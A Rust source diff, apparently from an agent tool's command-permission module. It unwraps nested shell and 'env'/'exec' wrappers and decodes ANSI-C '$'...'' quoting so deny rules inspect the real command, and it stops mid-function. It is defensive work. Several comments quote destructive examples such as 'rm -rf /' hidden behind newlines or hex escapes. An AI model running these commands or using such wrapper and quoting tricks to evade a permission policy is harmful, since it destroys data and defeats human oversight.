@@ -24,6 +24,422 @@ use globset::{Glob, GlobSet, GlobSetBuilder};
 /// so adversarial nested inputs cannot overflow the stack.
 const MAX_SHELL_NESTING_DEPTH: usize = 16;
 
+/// Maximum recursive POSIX shell `-c` unwrapping depth during command policy checks
+/// so nested `sh -c "bash -c ..."` wrappers cannot conceal denied commands or blow the stack.
+pub const MAX_SHELL_UNWRAP_DEPTH: usize = 8;
+
+/// Outcome of inspecting a parsed simple-command argv for a POSIX shell `-c` wrapper.
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+pub enum PosixShellUnwrap<'a> {
+    /// Program is not a POSIX shell `-c` invocation; `prog_idx` is the index in `argv`
+    /// after stripping any leading `env` wrapper(s).
+    NotShell { prog_idx: usize },
+    /// Recognized POSIX shell `-c` wrapper whose inner command script is safe to inspect.
+    /// `has_env_mutations` is `true` whenever a leading `env` wrapper carried any
+    /// `NAME=VALUE` assignment or environment/directory-mutating flag (`-i`, `-u`, `-C`,
+    /// `--unset`, `--chdir`). `trusted_wrapper` is `true` only when every `env` and shell
+    /// program in the wrapper chain is a bare PATH name or sits strictly in a trusted system
+    /// binary directory (`/bin`, `/usr/bin`, `/usr/local/bin`, `/opt/homebrew/bin`), so
+    /// worktree-local `./sh` or `./env` binaries never unwrap past `commands.allow`.
+    Script {
+        script: &'a str,
+        has_env_mutations: bool,
+        trusted_wrapper: bool,
+        strict_posix: bool,
+    },
+    /// Recognized `env` or POSIX shell wrapper with unknown flags, attached `-o<opt>`,
+    /// missing option operands, or unsafe trailing positional arguments that must fail closed.
+    Refused,
+}
+
+/// Returns `true` when `prog` is a bare PATH executable name (no `/`) or an absolute path
+/// directly inside a trusted system binary directory (`/bin`, `/usr/bin`, `/usr/local/bin`,
+/// `/opt/homebrew/bin`) with no `..` traversal.
+#[must_use]
+pub fn is_trusted_wrapper_program(prog: &str) -> bool {
+    if prog.is_empty() || prog.contains('\\') || prog.contains("..") {
+        return false;
+    }
+    if !prog.contains('/') {
+        return true;
+    }
+    let path = std::path::Path::new(prog);
+    let Some(parent) = path.parent().and_then(|p| p.to_str()) else {
+        return false;
+    };
+    matches!(
+        parent,
+        "/bin" | "/usr/bin" | "/usr/local/bin" | "/opt/homebrew/bin"
+    )
+}
+
+/// Returns `true` when `prog`'s basename (matched ASCII case-insensitively for macOS APFS)
+/// is a supported POSIX shell executable.
+#[must_use]
+pub fn is_posix_shell_name(prog: &str) -> bool {
+    let Some(bin_name) = std::path::Path::new(prog)
+        .file_name()
+        .and_then(|s| s.to_str())
+    else {
+        return false;
+    };
+    matches!(
+        bin_name.to_ascii_lowercase().as_str(),
+        "sh" | "bash" | "zsh" | "dash" | "ash" | "ksh" | "mksh" | "yash"
+    )
+}
+
+fn is_safe_shell_arg0(arg0: &str) -> bool {
+    matches!(
+        arg0.to_ascii_lowercase().as_str(),
+        "_" | "sh"
+            | "bash"
+            | "zsh"
+            | "dash"
+            | "ash"
+            | "ksh"
+            | "mksh"
+            | "yash"
+            | "/bin/sh"
+            | "/bin/bash"
+            | "/bin/zsh"
+            | "/bin/dash"
+            | "/bin/ash"
+            | "/bin/ksh"
+            | "/bin/mksh"
+            | "/bin/yash"
+            | "/usr/bin/sh"
+            | "/usr/bin/bash"
+            | "/usr/bin/zsh"
+            | "/usr/bin/dash"
+            | "/usr/bin/ash"
+            | "/usr/bin/ksh"
+            | "/usr/bin/mksh"
+            | "/usr/bin/yash"
+    )
+}
+
+/// Returns `true` when `prog` is a strict POSIX shell (`sh`, `dash`, `ash`) whose older
+/// releases may not recognize ANSI-C `$'...'` quoting inside `-c` scripts.
+fn is_strict_posix_shell_name(prog: &str) -> bool {
+    let Some(bin_name) = std::path::Path::new(prog)
+        .file_name()
+        .and_then(|s| s.to_str())
+    else {
+        return false;
+    };
+    matches!(
+        bin_name.to_ascii_lowercase().as_str(),
+        "sh" | "dash" | "ash"
+    )
+}
+
+/// Unwraps leading execution wrappers (`env`, `command`, `builtin`, `exec`, `nohup`) and
+/// POSIX shell `-c` wrappers from `argv` so command policies inspect the real inner command
+/// rather than stopping at the wrapper. `trusted_wrapper` stays `true` only for bare/system
+/// `env` + POSIX shell `-c` (never for `command`/`builtin`/`exec`/`nohup` or local paths),
+/// so `commands.allow` never unwraps arbitrary wrappers while `commands.deny` sees through them.
+/// Fails closed (`Refused`) on unrecognized flags, attached `-o<opt>` clusters (which `zsh`
+/// parses without consuming the next argv word), missing option operands, or unsafe trailing
+/// positional `$0`/`$1+` args.
+#[must_use]
+pub fn unwrap_posix_shell_argv<'a>(argv: &[&'a str]) -> PosixShellUnwrap<'a> {
+    let mut idx = 0usize;
+    let mut has_env_mutations = false;
+    let mut trusted_wrapper = true;
+    // Strip arbitrarily chained leading execution wrappers (`command env nohup exec bash -c ...`),
+    // matching executable basenames ASCII case-insensitively for macOS APFS.
+    while let Some(&first) = argv.get(idx) {
+        let Some(base_lower) = std::path::Path::new(first)
+            .file_name()
+            .and_then(|s| s.to_str())
+            .map(str::to_ascii_lowercase)
+        else {
+            break;
+        };
+        match base_lower.as_str() {
+            "env" => {
+                if !is_trusted_wrapper_program(first) {
+                    trusted_wrapper = false;
+                }
+                idx += 1;
+                let mut end_of_opts = false;
+                while let Some(&tok) = argv.get(idx) {
+                    if !end_of_opts && tok == "--" {
+                        end_of_opts = true;
+                        idx += 1;
+                        continue;
+                    }
+                    if !end_of_opts {
+                        if matches!(tok, "-i" | "-" | "--ignore-environment") {
+                            has_env_mutations = true;
+                            idx += 1;
+                        } else if matches!(tok, "-0" | "--null") {
+                            idx += 1;
+                        } else if matches!(tok, "-u" | "-C" | "--unset" | "--chdir") {
+                            if argv.get(idx + 1).is_none() {
+                                return PosixShellUnwrap::Refused;
+                            }
+                            has_env_mutations = true;
+                            idx += 2;
+                        } else if tok.starts_with("--unset=") || tok.starts_with("--chdir=") {
+                            has_env_mutations = true;
+                            idx += 1;
+                        } else if matches!(tok, "--version" | "--help")
+                            && argv.get(idx + 1).is_none()
+                        {
+                            return PosixShellUnwrap::NotShell { prog_idx: 0 };
+                        } else if tok.starts_with('-') {
+                            return PosixShellUnwrap::Refused;
+                        } else if tok.contains('=') {
+                            has_env_mutations = true;
+                            idx += 1;
+                        } else {
+                            break;
+                        }
+                    } else if tok.contains('=') {
+                        has_env_mutations = true;
+                        idx += 1;
+                    } else {
+                        break;
+                    }
+                }
+            }
+            "command" => {
+                let saved_idx = idx;
+                let mut probe = idx + 1;
+                let mut query_only = false;
+                while let Some(&tok) = argv.get(probe) {
+                    if tok == "--" || tok == "-" {
+                        probe += 1;
+                        break;
+                    }
+                    if let Some(flags) = tok.strip_prefix('-') {
+                        if flags.is_empty() || flags.starts_with('-') {
+                            return PosixShellUnwrap::Refused;
+                        }
+                        for ch in flags.chars() {
+                            match ch {
+                                'p' => {}
+                                'v' | 'V' => query_only = true,
+                                _ => return PosixShellUnwrap::Refused,
+                            }
+                        }
+                        probe += 1;
+                    } else {
+                        break;
+                    }
+                }
+                if query_only {
+                    // `command -v` / `command -V` only prints a command path and does not execute it.
+                    idx = saved_idx;
+                    break;
+                }
+                trusted_wrapper = false;
+                has_env_mutations = true;
+                idx = probe;
+            }
+            "builtin" => {
+                trusted_wrapper = false;
+                has_env_mutations = true;
+                idx += 1;
+                while let Some(&tok) = argv.get(idx) {
+                    if tok == "--" || tok == "-" {
+                        idx += 1;
+                    } else if tok.starts_with('-') {
+                        return PosixShellUnwrap::Refused;
+                    } else {
+                        break;
+                    }
+                }
+            }
+            "exec" => {
+                trusted_wrapper = false;
+                has_env_mutations = true;
+                idx += 1;
+                while let Some(&tok) = argv.get(idx) {
+                    if tok == "--" || tok == "-" {
+                        idx += 1;
+                        break;
+                    }
+                    if tok == "-a" {
+                        if argv.get(idx + 1).is_none() {
+                            return PosixShellUnwrap::Refused;
+                        }
+                        idx += 2;
+                    } else if let Some(flags) = tok.strip_prefix('-') {
+                        if flags.is_empty() || flags.starts_with('-') {
+                            return PosixShellUnwrap::Refused;
+                        }
+                        let chars: Vec<char> = flags.chars().collect();
+                        let mut takes_arg = false;
+                        for (pos, &ch) in chars.iter().enumerate() {
+                            match ch {
+                                'c' | 'l' => {}
+                                'a' if pos + 1 == chars.len() => takes_arg = true,
+                                _ => return PosixShellUnwrap::Refused,
+                            }
+                        }
+                        if takes_arg {
+                            if argv.get(idx + 1).is_none() {
+                                return PosixShellUnwrap::Refused;
+                            }
+                            idx += 2;
+                        } else {
+                            idx += 1;
+                        }
+                    } else {
+                        break;
+                    }
+                }
+            }
+            "nohup" => {
+                trusted_wrapper = false;
+                has_env_mutations = true;
+                idx += 1;
+                if let Some(&tok) = argv.get(idx) {
+                    if tok == "--" {
+                        idx += 1;
+                    } else if matches!(tok, "--version" | "--help") && argv.get(idx + 1).is_none() {
+                        return PosixShellUnwrap::NotShell { prog_idx: 0 };
+                    } else if tok.starts_with('-') {
+                        return PosixShellUnwrap::Refused;
+                    }
+                }
+            }
+            _ => break,
+        }
+    }
+
+    let prog_idx = idx;
+    let Some(&prog) = argv.get(prog_idx) else {
+        return PosixShellUnwrap::NotShell { prog_idx: 0 };
+    };
+    if !is_posix_shell_name(prog) {
+        return PosixShellUnwrap::NotShell { prog_idx };
+    }
+    if !is_trusted_wrapper_program(prog) {
+        trusted_wrapper = false;
+    }
+
+    idx += 1;
+    let mut saw_c = false;
+    let mut saw_double_dash = false;
+    // Continue scanning shell options even after `-c` because POSIX shells accept options
+    // placed after `-c` (for example `bash -c -e 'cmd'` and `bash -c -o pipefail 'cmd'`).
+    while let Some(&tok) = argv.get(idx) {
+        if tok == "--" {
+            idx += 1;
+            saw_double_dash = true;
+            break;
+        }
+        if !saw_c && matches!(tok, "--version" | "--help") && argv.get(idx + 1).is_none() {
+            return PosixShellUnwrap::NotShell { prog_idx };
+        }
+        if matches!(tok, "--login" | "--noprofile" | "--norc") {
+            idx += 1;
+            continue;
+        }
+        if tok == "-o" || tok == "+o" {
+            let Some(&opt_name) = argv.get(idx + 1) else {
+                return PosixShellUnwrap::Refused;
+            };
+            if opt_name.is_empty() || opt_name.starts_with('-') || opt_name.starts_with('+') {
+                return PosixShellUnwrap::Refused;
+            }
+            idx += 2;
+            continue;
+        }
+        if let Some(short_flags) = tok.strip_prefix('-') {
+            if short_flags.is_empty() || short_flags.starts_with('-') {
+                return PosixShellUnwrap::Refused;
+            }
+            let chars: Vec<char> = short_flags.chars().collect();
+            let mut consumes_one_opt = false;
+            for (pos, &ch) in chars.iter().enumerate() {
+                match ch {
+                    'c' => saw_c = true,
+                    'l' | 'e' | 'u' | 'x' | 'i' | 'f' | 'a' | 'v' | 'h' | 'm' | 'p' => {}
+                    // Only permit `o` as the final character in a short-flag cluster (e.g.
+                    // `-euo pipefail`), because `zsh`/`dash`/`ksh` parse trailing characters
+                    // after `o` (`-opipefail`, `-oo`) as an attached option name consuming 0 args.
+                    'o' if pos + 1 == chars.len() => consumes_one_opt = true,
+                    _ => return PosixShellUnwrap::Refused,
+                }
+            }
+            if consumes_one_opt {
+                let Some(&opt_name) = argv.get(idx + 1) else {
+                    return PosixShellUnwrap::Refused;
+                };
+                if opt_name.is_empty() || opt_name.starts_with('-') || opt_name.starts_with('+') {
+                    return PosixShellUnwrap::Refused;
+                }
+                idx += 2;
+            } else {
+                idx += 1;
+            }
+            continue;
+        }
+        if let Some(plus_flags) = tok.strip_prefix('+') {
+            if plus_flags.is_empty() {
+                return PosixShellUnwrap::Refused;
+            }
+            let chars: Vec<char> = plus_flags.chars().collect();
+            let mut consumes_one_opt = false;
+            for (pos, &ch) in chars.iter().enumerate() {
+                match ch {
+                    'l' | 'e' | 'u' | 'x' | 'i' | 'f' | 'a' | 'v' | 'h' | 'm' | 'p' => {}
+                    'o' if pos + 1 == chars.len() => consumes_one_opt = true,
+                    _ => return PosixShellUnwrap::Refused,
+                }
+            }
+            if consumes_one_opt {
+                let Some(&opt_name) = argv.get(idx + 1) else {
+                    return PosixShellUnwrap::Refused;
+                };
+                if opt_name.is_empty() || opt_name.starts_with('-') || opt_name.starts_with('+') {
+                    return PosixShellUnwrap::Refused;
+                }
+                idx += 2;
+            } else {
+                idx += 1;
+            }
+            continue;
+        }
+        break;
+    }
+
+    if saw_c {
+        let Some(&script) = argv.get(idx) else {
+            return PosixShellUnwrap::Refused;
+        };
+        if script.trim().is_empty() {
+            return PosixShellUnwrap::Refused;
+        }
+        if !saw_double_dash && (script.starts_with('-') || script.starts_with('+')) {
+            return PosixShellUnwrap::Refused;
+        }
+        // Reject `$1+` positional arguments and non-shell `$0` values (strictly matching a
+        // closed shell-name set rather than `Path::file_name()` so `#/sh` suffixes cannot pass).
+        if argv.len() > idx + 2 {
+            return PosixShellUnwrap::Refused;
+        }
+        if let Some(&arg0) = argv.get(idx + 1) {
+            if !is_safe_shell_arg0(arg0) {
+                return PosixShellUnwrap::Refused;
+            }
+        }
+        PosixShellUnwrap::Script {
+            script,
+            has_env_mutations,
+            trusted_wrapper,
+            strict_posix: is_strict_posix_shell_name(prog),
+        }
+    } else {
+        PosixShellUnwrap::NotShell { prog_idx }
+    }
+}
+
 /// One simple command extracted from a parsed POSIX shell AST.
 #[derive(Debug, Clone, PartialEq, Eq)]
 pub struct ParsedSimpleCommand {
@@ -37,6 +453,8 @@ pub struct ParsedSimpleCommand {
     pub has_expansion: bool,
     /// True if `argv[0]` itself depends on a dynamic expansion (`$CMD`).
     pub has_dynamic_program: bool,
+    /// True if any word in `argv` used ANSI-C `$'...'` quoting.
+    pub has_ansi_c_words: bool,
 }
 
 /// Structural analysis of a raw POSIX shell command string.
@@ -55,6 +473,13 @@ pub struct ParsedShellCommand {
     /// True if the command contains arithmetic evaluation (`$((...))`) or non-trivial
     /// parameter expansion (default/assign/error/alt, pattern/replace, indirect, or indexed).
     pub has_unsafe_expansion: bool,
+    /// True if the command contains any ANSI-C `$'...'` word anywhere (argv, assignments,
+    /// redirections, or heredocs).
+    pub has_any_ansi_c: bool,
+    /// True if the command contains an ANSI-C `$'...'` escape whose interpretation diverges
+    /// across shells (`\'`, `\x`, `\u`, `\U`, octal overflow `> 0xff`, non-standalone or
+    /// trailing-content NUL differentials, `\c`, `\C-`, or unrecognized escapes).
+    pub has_ambiguous_ansi_c: bool,
 }
 
 impl ParsedShellCommand {
@@ -328,61 +753,62 @@ fn walk_compound_command(
     }
 }
 
+#[derive(Default)]
+struct SimpleCommandAcc {
+    argv: Vec<String>,
+    has_prefix_assignments: bool,
+    has_expansion: bool,
+    has_dynamic_program: bool,
+    has_ansi_c_words: bool,
+}
+
+#[derive(Default)]
+struct WordRenderAcc {
+    rendered: String,
+    expanded: bool,
+    has_ansi_c: bool,
+}
+
 fn walk_simple_command(
     simple: &SimpleCommand,
     depth: usize,
     state: &mut WalkState,
 ) -> Result<(), String> {
-    let mut argv = Vec::new();
-    let mut has_prefix_assignments = false;
-    let mut has_expansion = false;
-    let mut has_dynamic_program = false;
+    let mut acc = SimpleCommandAcc::default();
 
     if let Some(prefix) = &simple.prefix {
         for item in &prefix.0 {
-            inspect_prefix_or_suffix_item(
-                item,
-                true,
-                depth,
-                state,
-                &mut argv,
-                &mut has_prefix_assignments,
-                &mut has_expansion,
-            )?;
+            inspect_prefix_or_suffix_item(item, true, depth, state, &mut acc)?;
         }
     }
 
     if let Some(word_or_name) = &simple.word_or_name {
-        let (text, expanded) = inspect_word(word_or_name, depth, state)?;
-        if expanded {
-            has_expansion = true;
-            has_dynamic_program = true;
+        let rendered = inspect_word(word_or_name, depth, state)?;
+        if rendered.expanded {
+            acc.has_expansion = true;
+            acc.has_dynamic_program = true;
         }
-        argv.push(text);
+        if rendered.has_ansi_c {
+            acc.has_ansi_c_words = true;
+        }
+        acc.argv.push(rendered.rendered);
     }
 
     if let Some(suffix) = &simple.suffix {
         for item in &suffix.0 {
-            inspect_prefix_or_suffix_item(
-                item,
-                false,
-                depth,
-                state,
-                &mut argv,
-                &mut has_prefix_assignments,
-                &mut has_expansion,
-            )?;
+            inspect_prefix_or_suffix_item(item, false, depth, state, &mut acc)?;
         }
     }
 
-    let normalized = argv.join(" ");
-    if !argv.is_empty() || has_prefix_assignments {
+    let normalized = acc.argv.join(" ");
+    if !acc.argv.is_empty() || acc.has_prefix_assignments {
         state.out.simple_commands.push(ParsedSimpleCommand {
-            argv,
+            argv: acc.argv,
             normalized,
-            has_prefix_assignments,
-            has_expansion,
-            has_dynamic_program,
+            has_prefix_assignments: acc.has_prefix_assignments,
+            has_expansion: acc.has_expansion,
+            has_dynamic_program: acc.has_dynamic_program,
+            has_ansi_c_words: acc.has_ansi_c_words,
         });
     }
     Ok(())
@@ -393,31 +819,35 @@ fn inspect_prefix_or_suffix_item(
     is_prefix: bool,
     depth: usize,
     state: &mut WalkState,
-    argv: &mut Vec<String>,
-    has_prefix_assignments: &mut bool,
-    has_expansion: &mut bool,
+    acc: &mut SimpleCommandAcc,
 ) -> Result<(), String> {
     match item {
         CommandPrefixOrSuffixItem::IoRedirect(redir) => {
             walk_io_redirect(redir, depth, state)?;
         }
         CommandPrefixOrSuffixItem::Word(w) => {
-            let (text, expanded) = inspect_word(w, depth, state)?;
-            if expanded {
-                *has_expansion = true;
+            let rendered = inspect_word(w, depth, state)?;
+            if rendered.expanded {
+                acc.has_expansion = true;
             }
-            argv.push(text);
+            if rendered.has_ansi_c {
+                acc.has_ansi_c_words = true;
+            }
+            acc.argv.push(rendered.rendered);
         }
         CommandPrefixOrSuffixItem::AssignmentWord(_, w) => {
             if is_prefix {
-                *has_prefix_assignments = true;
+                acc.has_prefix_assignments = true;
             }
-            let (text, expanded) = inspect_word(w, depth, state)?;
-            if expanded {
-                *has_expansion = true;
+            let rendered = inspect_word(w, depth, state)?;
+            if rendered.expanded {
+                acc.has_expansion = true;
             }
             if !is_prefix {
-                argv.push(text);
+                if rendered.has_ansi_c {
+                    acc.has_ansi_c_words = true;
+                }
+                acc.argv.push(rendered.rendered);
             }
         }
         CommandPrefixOrSuffixItem::ProcessSubstitution(_, sub) => {
@@ -428,29 +858,16 @@ fn inspect_prefix_or_suffix_item(
     Ok(())
 }
 
-fn inspect_word(
-    word: &Word,
-    depth: usize,
-    state: &mut WalkState,
-) -> Result<(String, bool), String> {
+fn inspect_word(word: &Word, depth: usize, state: &mut WalkState) -> Result<WordRenderAcc, String> {
     if depth > MAX_SHELL_NESTING_DEPTH {
         return Err("shell command exceeds maximum nesting depth".to_string());
     }
     let options = ParserOptions::default();
     let pieces = word::parse(&word.value, &options)
         .map_err(|err| format!("invalid shell word `{}`: {err}", word.value))?;
-    let mut rendered = String::new();
-    let mut expanded = false;
-    inspect_word_pieces(
-        &word.value,
-        &pieces,
-        false,
-        depth,
-        state,
-        &mut rendered,
-        &mut expanded,
-    )?;
-    Ok((rendered, expanded))
+    let mut acc = WordRenderAcc::default();
+    inspect_word_pieces(&word.value, &pieces, false, depth, state, &mut acc)?;
+    Ok(acc)
 }
 
 fn inspect_heredoc_text(raw: &str, depth: usize, state: &mut WalkState) -> Result<(), String> {
@@ -463,17 +880,8 @@ fn inspect_heredoc_text(raw: &str, depth: usize, state: &mut WalkState) -> Resul
     let options = ParserOptions::default();
     let pieces = word::parse_heredoc(raw, &options)
         .map_err(|err| format!("invalid shell expansion text `{raw}`: {err}"))?;
-    let mut rendered = String::new();
-    let mut expanded = false;
-    inspect_word_pieces(
-        raw,
-        &pieces,
-        true,
-        depth,
-        state,
-        &mut rendered,
-        &mut expanded,
-    )
+    let mut acc = WordRenderAcc::default();
+    inspect_word_pieces(raw, &pieces, true, depth, state, &mut acc)
 }
 
 fn inspect_sub_word_text(
@@ -495,17 +903,8 @@ fn inspect_sub_word_text(
         word::parse(raw, &options)
     }
     .map_err(|err| format!("invalid shell parameter sub-expression `{raw}`: {err}"))?;
-    let mut rendered = String::new();
-    let mut expanded = false;
-    inspect_word_pieces(
-        raw,
-        &pieces,
-        in_double_quotes,
-        depth,
-        state,
-        &mut rendered,
-        &mut expanded,
-    )
+    let mut acc = WordRenderAcc::default();
+    inspect_word_pieces(raw, &pieces, in_double_quotes, depth, state, &mut acc)
 }
 
 fn inspect_parameter(param: &Parameter, depth: usize, state: &mut WalkState) -> Result<(), String> {
@@ -650,58 +1049,222 @@ fn inspect_word_pieces(
     in_double_quotes: bool,
     depth: usize,
     state: &mut WalkState,
-    rendered: &mut String,
-    expanded: &mut bool,
+    acc: &mut WordRenderAcc,
 ) -> Result<(), String> {
     if depth > MAX_SHELL_NESTING_DEPTH {
         return Err("shell command exceeds maximum nesting depth".to_string());
     }
     for pws in pieces {
         match &pws.piece {
-            WordPiece::Text(s) | WordPiece::SingleQuotedText(s) | WordPiece::AnsiCQuotedText(s) => {
-                rendered.push_str(s)
+            WordPiece::Text(s) | WordPiece::SingleQuotedText(s) => acc.rendered.push_str(s),
+            WordPiece::AnsiCQuotedText(s) => {
+                // ANSI-C `$'...'` quoting can embed newlines, spaces, or hex-escaped command
+                // names (`$'cargo test\nrm -rf /'`, `$'\x72\x6d'`); refuse it under allowlists
+                // and decode its escapes so deny rules inspect the real runtime text.
+                acc.expanded = true;
+                acc.has_ansi_c = true;
+                state.out.has_unsafe_expansion = true;
+                state.out.has_any_ansi_c = true;
+                let (decoded, ambiguous, saw_nul) = decode_ansi_c_quoted(s);
+                // Any decoded NUL concatenated with adjacent word text (`rm$'\0'x`, `$'rm\0'x`)
+                // diverges across bash vs zsh/execve; allow only a standalone NUL-only literal
+                // (`$'\0'` as the entire word, e.g. `read -r -d $'\0'`) to stay unambiguous.
+                let standalone_nul = !in_double_quotes && pieces.len() == 1 && decoded.is_empty();
+                if ambiguous || (saw_nul && !standalone_nul) {
+                    state.out.has_ambiguous_ansi_c = true;
+                }
+                acc.rendered.push_str(&decoded);
             }
             WordPiece::EscapeSequence(s) => {
-                rendered.push_str(s.strip_prefix('\\').unwrap_or(s));
+                acc.rendered.push_str(s.strip_prefix('\\').unwrap_or(s));
             }
-            WordPiece::DoubleQuotedSequence(inner)
-            | WordPiece::GettextDoubleQuotedSequence(inner) => {
-                inspect_word_pieces(raw_word, inner, true, depth, state, rendered, expanded)?;
+            WordPiece::DoubleQuotedSequence(inner) => {
+                inspect_word_pieces(raw_word, inner, true, depth, state, acc)?;
+            }
+            WordPiece::GettextDoubleQuotedSequence(inner) => {
+                // `$"..."` has shell-dependent locale translation semantics; treat as unsafe
+                // expansion so allowlists reject it while still walking inner substitutions.
+                acc.expanded = true;
+                state.out.has_unsafe_expansion = true;
+                inspect_word_pieces(raw_word, inner, true, depth, state, acc)?;
             }
             WordPiece::CommandSubstitution(inner_cmd)
             | WordPiece::BackquotedCommandSubstitution(inner_cmd) => {
                 state.out.has_substitution = true;
-                *expanded = true;
-                rendered.push_str("$(");
-                rendered.push_str(inner_cmd);
-                rendered.push(')');
+                acc.expanded = true;
+                acc.rendered.push_str("$(");
+                acc.rendered.push_str(inner_cmd);
+                acc.rendered.push(')');
                 if !inner_cmd.trim().is_empty() {
                     parse_into_state(inner_cmd, depth + 1, state)?;
                 }
             }
             WordPiece::ParameterExpansion(param_expr) => {
-                *expanded = true;
+                acc.expanded = true;
                 inspect_parameter_expr(param_expr, in_double_quotes, depth, state)?;
                 if let Some(slice) = raw_word.get(pws.start_index..pws.end_index) {
-                    rendered.push_str(slice);
+                    acc.rendered.push_str(slice);
                 }
             }
             WordPiece::ArithmeticExpression(arith) => {
-                *expanded = true;
+                acc.expanded = true;
                 inspect_unexpanded_arith(arith, depth + 1, state)?;
                 if let Some(slice) = raw_word.get(pws.start_index..pws.end_index) {
-                    rendered.push_str(slice);
+                    acc.rendered.push_str(slice);
                 }
             }
             WordPiece::TildeExpansion(_) => {
-                *expanded = true;
+                acc.expanded = true;
                 if let Some(slice) = raw_word.get(pws.start_index..pws.end_index) {
-                    rendered.push_str(slice);
+                    acc.rendered.push_str(slice);
                 }
             }
         }
     }
     Ok(())
+}
+
+/// Decodes POSIX/bash ANSI-C `$'...'` escape sequences so command deny rules and nested shell
+/// unwrapping evaluate the actual runtime bytes. Returns `(decoded, ambiguous, saw_nul)`.
+/// Truncates at the first decoded NUL byte like bash (keeping standalone `read -d $'\0'` valid
+/// even under active deny rules), and flags shell-dialect-ambiguous escapes (`\'`, `\x`, `\u`,
+/// `\U`, octal overflow `> 0xff`, trailing content after NUL where zsh keeps bytes that bash
+/// truncates, `\c`, `\C-`, or unrecognized escapes) so active command policies fail closed on
+/// parser differentials across bash 3.2/5, dash, ash, ksh, and zsh while empty default policies
+/// remain permissive.
+fn decode_ansi_c_quoted(raw: &str) -> (String, bool, bool) {
+    let mut out = String::with_capacity(raw.len());
+    let mut ambiguous = false;
+    let mut saw_nul = false;
+    let mut chars = raw.chars().peekable();
+    while let Some(ch) = chars.next() {
+        if ch == '\0' {
+            saw_nul = true;
+            if chars.peek().is_some() {
+                ambiguous = true;
+            }
+            break;
+        }
+        if ch != '\\' {
+            out.push(ch);
+            continue;
+        }
+        let Some(esc) = chars.next() else {
+            out.push('\\');
+            break;
+        };
+        match esc {
+            'a' => out.push('\x07'),
+            'b' => out.push('\x08'),
+            'e' | 'E' => out.push('\x1b'),
+            'f' => out.push('\x0c'),
+            'n' => out.push('\n'),
+            'r' => out.push('\r'),
+            't' => out.push('\t'),
+            'v' => out.push('\x0b'),
+            '\\' => out.push('\\'),
+            '\'' => {
+                // Shells without ANSI-C `$'...'` support (`dash < 0.5.12`, `busybox ash`) close
+                // the single-quoted literal at `\'`, letting trailing text execute unquoted.
+                ambiguous = true;
+                out.push('\'');
+            }
+            '"' => out.push('"'),
+            '?' => out.push('?'),
+            '0'..='7' => {
+                let mut val = esc as u32 - '0' as u32;
+                for _ in 0..2 {
+                    match chars.peek().copied() {
+                        Some(d @ '0'..='7') => {
+                            chars.next();
+                            val = (val << 3) | (d as u32 - '0' as u32);
+                        }
+                        _ => break,
+                    }
+                }
+                if val > 0xff {
+                    ambiguous = true;
+                }
+                let byte = (val & 0xff) as u8;
+                if byte == 0 {
+                    // Bash truncates `$'...'` at NUL whereas zsh retains NUL bytes and subsequent
+                    // characters; flag trailing characters after NUL as dialect-ambiguous while
+                    // keeping standalone `$'\0'` (e.g. `read -r -d $'\0'`) unambiguous.
+                    saw_nul = true;
+                    if chars.peek().is_some() {
+                        ambiguous = true;
+                    }
+                    break;
+                }
+                out.push(char::from(byte));
+            }
+            'x' => {
+                // POSIX `dash` does not support `\xHH` in `$'...'` and ksh/bash differ on braced
+                // or 3+ hex digits; mark ambiguous under active policies while still decoding
+                // best-effort for default empty policies (`printf %s $'\x00'`).
+                ambiguous = true;
+                let mut val = 0u32;
+                let mut digits = 0usize;
+                while digits < 2 {
+                    match chars.peek().and_then(|c| c.to_digit(16)) {
+                        Some(d) => {
+                            chars.next();
+                            val = (val << 4) | d;
+                            digits += 1;
+                        }
+                        None => break,
+                    }
+                }
+                if digits == 0 || chars.peek().is_some_and(|c| c.is_ascii_hexdigit()) {
+                    out.push('\\');
+                    out.push('x');
+                } else {
+                    let byte = (val & 0xff) as u8;
+                    if byte == 0 {
+                        saw_nul = true;
+                        break;
+                    }
+                    out.push(char::from(byte));
+                }
+            }
+            'u' | 'U' => {
+                // macOS `/bin/bash` 3.2, `/bin/sh`, and Linux `dash` leave `\u`/`\U` literal
+                // inside `$'...'` (and bash 5 in C locale leaves non-ASCII literal); mark
+                // ambiguous under active policies to prevent cross-shell parser differentials.
+                ambiguous = true;
+                let max_digits = if esc == 'u' { 4 } else { 8 };
+                let mut val = 0u32;
+                let mut digits = 0usize;
+                while digits < max_digits {
+                    match chars.peek().and_then(|c| c.to_digit(16)) {
+                        Some(d) => {
+                            chars.next();
+                            val = (val << 4) | d;
+                            digits += 1;
+                        }
+                        None => break,
+                    }
+                }
+                if digits == 0 {
+                    out.push('\\');
+                    out.push(esc);
+                } else if val == 0 {
+                    saw_nul = true;
+                    break;
+                } else if let Some(decoded) = char::from_u32(val) {
+                    out.push(decoded);
+                }
+            }
+            // `\c` differs incompatibly across bash 3.2, bash 5.x (`\c\\`), and zsh (literal `c`);
+            // unknown escapes like zsh `\C-J` / `\M-` also diverge across shells.
+            other => {
+                ambiguous = true;
+                out.push('\\');
+                out.push(other);
+            }
+        }
+    }
+    (out, ambiguous, saw_nul)
 }
 
 /// Result of evaluating a raw shell command against a [`CompiledCommandPolicy`].
@@ -866,21 +1429,11 @@ impl CompiledCommandPolicy {
             }
         };
 
-        // 1. Deny rules take precedence across the raw command AND every extracted
-        //    simple command in chains, pipes, subshells, and command substitutions.
-        if !self.deny.is_empty() {
-            if let Some(rule) = self.deny.matches_raw_text(trimmed) {
-                return CommandPolicyVerdict::Deny(format!(
-                    "shell command `{trimmed}` denied by permissions.commands.deny rule `{rule}`"
-                ));
-            }
-            for cmd in &parsed.simple_commands {
-                if let Some(rule) = self.deny.matched_rule(&cmd.argv, &cmd.normalized) {
-                    return CommandPolicyVerdict::Deny(format!(
-                        "shell command `{trimmed}` denied by permissions.commands.deny rule `{rule}`"
-                    ));
-                }
-            }
+        // 1. Deny rules take precedence across the raw command, every extracted simple command
+        //    in chains, pipes, subshells, and substitutions, and recursively unwrapped POSIX
+        //    shell `-c` invocations.
+        if let Some(reason) = self.check_deny_and_unwrap(trimmed, &parsed, 0) {
+            return CommandPolicyVerdict::Deny(reason);
         }
 
         // 2. When an allowlist is active, reject shell metacharacter chaining,
@@ -905,6 +1458,171 @@ impl CompiledCommandPolicy {
         }
 
         CommandPolicyVerdict::Allow
+    }
+
+    fn match_deny_argv(&self, argv: &[String]) -> Option<&str> {
+        let normalized = argv.join(" ");
+        if let Some(rule) = self.deny.matched_rule(argv, &normalized) {
+            return Some(rule);
+        }
+        // Also match against the lowercased executable basename so `/bin/rm -rf /` and
